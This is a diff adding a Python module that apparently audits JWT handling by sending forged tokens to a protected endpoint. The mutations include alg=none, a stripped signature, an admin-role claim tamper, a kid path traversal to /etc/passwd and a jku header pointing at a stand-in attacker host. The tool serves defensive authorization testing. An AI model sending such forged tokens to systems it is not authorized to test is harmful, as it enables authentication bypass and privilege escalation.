@@ -1,0 +1,165 @@
+#!/usr/bin/env python3
+"""jwt_audit.py - JWT acceptance testing against a protected endpoint.
+
+Methodology: differential. A valid token establishes the baseline; a mutation
+must be rejected. If the server accepts a token it should not, that is the
+finding. Evidence is the returned protected data.
+
+Mutations: alg=none, stripped signature, expired exp, role/admin claim tamper,
+kid traversal, jku injection.
+
+Config (--jwt-audit jwt.json):
+
+{
+  "confirm": true,
+  "endpoint": "/api/me",
+  "method": "GET",
+  "token": "<valid JWT>",
+  "allow_state_change": false
+}
+"""
+import base64
+import json
+import time
+from typing import List
+from urllib.parse import urljoin
+
+import requests
+from requests.packages.urllib3.exceptions import InsecureRequestWarning
+
+try:
+    from modules._differential import probe_reachable, unreachable_report
+except ImportError:  # direct execution from modules/
+    from _differential import probe_reachable, unreachable_report
+
+requests.packages.urllib3.disable_warnings(InsecureRequestWarning)
+
+FINDINGS = []
+
+
+def finding(severity, title, url, detail="", evidence=""):
+    f = {"module": "jwt_audit", "severity": severity, "title": title,
+         "url": url, "detail": detail, "evidence": (evidence or "")[:500]}
+    FINDINGS.append(f)
+    print(f"\033[1;31m[{severity}]\033[0m {title} :: {detail}", flush=True)
+
+
+def _b64d(s):
+    s += "=" * (-len(s) % 4)
+    return base64.urlsafe_b64decode(s.encode())
+
+
+def _b64e(b):
+    return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+
+def _split(token):
+    parts = token.split(".")
+    if len(parts) < 2:
+        return None, None, ""
+    try:
+        header = json.loads(_b64d(parts[0]))
+        payload = json.loads(_b64d(parts[1]))
+    except Exception:  # noqa: BLE001
+        return None, None, ""
+    return header, payload, (parts[2] if len(parts) > 2 else "")
+
+
+def _forge(header, payload, sig=""):
+    h = _b64e(json.dumps(header, separators=(",", ":")).encode())
+    p = _b64e(json.dumps(payload, separators=(",", ":")).encode())
+    return f"{h}.{p}.{sig}"
+
+
+def _call(url, method, token):
+    headers = {"Authorization": f"Bearer {token}"} if token else {}
+    try:
+        return requests.request(method, url, headers=headers, timeout=15,
+                                verify=False, allow_redirects=False)
+    except Exception:  # noqa: BLE001
+        return None
+
+
+def _ok(r):
+    return r is not None and 200 <= r.status_code < 300
+
+
+def _same_json(a, b):
+    try:
+        return a.json() == b.json()
+    except Exception:  # noqa: BLE001
+        return False
+
+
+def run(targets: List[str], auth_token: str = None, jwt_audit: str = None):
+    if not jwt_audit:
+        print("[SKIP] jwt_audit: no --jwt-audit config", flush=True)
+        return []
+    try:
+        with open(jwt_audit) as fh:
+            cfg = json.load(fh)
+    except Exception as e:  # noqa: BLE001
+        print(f"[ERROR] jwt_audit: cannot read config: {e}", flush=True)
+        return []
+    if cfg.get("confirm") is not True:
+        print("[REFUSE] jwt_audit: confirm is not true", flush=True)
+        return []
+
+    method = cfg.get("method", "GET").upper()
+    if method not in ("GET", "HEAD", "OPTIONS") and not cfg.get("allow_state_change"):
+        print(f"[SKIP] jwt_audit: {method} needs allow_state_change", flush=True)
+        return []
+
+    token = cfg.get("token", "")
+    header, payload, sig = _split(token)
+    if not header or not payload:
+        print("[ERROR] jwt_audit: token is not a decodable JWT", flush=True)
+        return []
+
+    mutations = {
+        "alg=none": _forge({**header, "alg": "none"}, payload, ""),
+        "stripped signature": _forge(header, payload, ""),
+        "expired": _forge(header, {**payload, "exp": int(time.time()) - 3600}, sig),
+        "role tamper": _forge(header, {**payload, "role": "admin", "is_admin": True}, sig),
+        "kid traversal": _forge({**header, "kid": "../../../../etc/passwd"}, payload, sig),
+        "jku injection": _forge({**header, "jku": "https://attacker.invalid/jwks.json"},
+                                payload, sig),
+    }
+
+    for base in targets:
+        ok, why = probe_reachable(requests.Session(), base)
+        if not ok:
+            unreachable_report(__name__, base, why)
+            continue
+        url = (cfg["endpoint"] if cfg["endpoint"].startswith(("http://", "https://"))
+               else urljoin(base, cfg["endpoint"]))
+
+        baseline = _call(url, method, token)
+        if not _ok(baseline):
+            print(f"[skip] jwt_audit: baseline token not accepted "
+                  f"({getattr(baseline, 'status_code', None)})", flush=True)
+            continue
+
+        anon = _call(url, method, None)
+        if _ok(anon) and _same_json(baseline, anon):
+            finding("CRITICAL", "Protected endpoint accepts anonymous access", url,
+                    "no token required", anon.text[:300])
+
+        for label, forged in mutations.items():
+            r = _call(url, method, forged)
+            if not _ok(r):
+                continue
+            if _same_json(baseline, r):
+                finding("CRITICAL", f"JWT accepted after {label}", url,
+                        "server returned the baseline protected data",
+                        r.text[:300])
+            else:
+                finding("HIGH", f"JWT accepted after {label} (different body)", url,
+                        "verify manually: token was accepted", r.text[:200])
+
+    return FINDINGS
+
+
+if __name__ == "__main__":  # pragma: no cover
+    import sys
+    print(run(sys.argv[1:]))
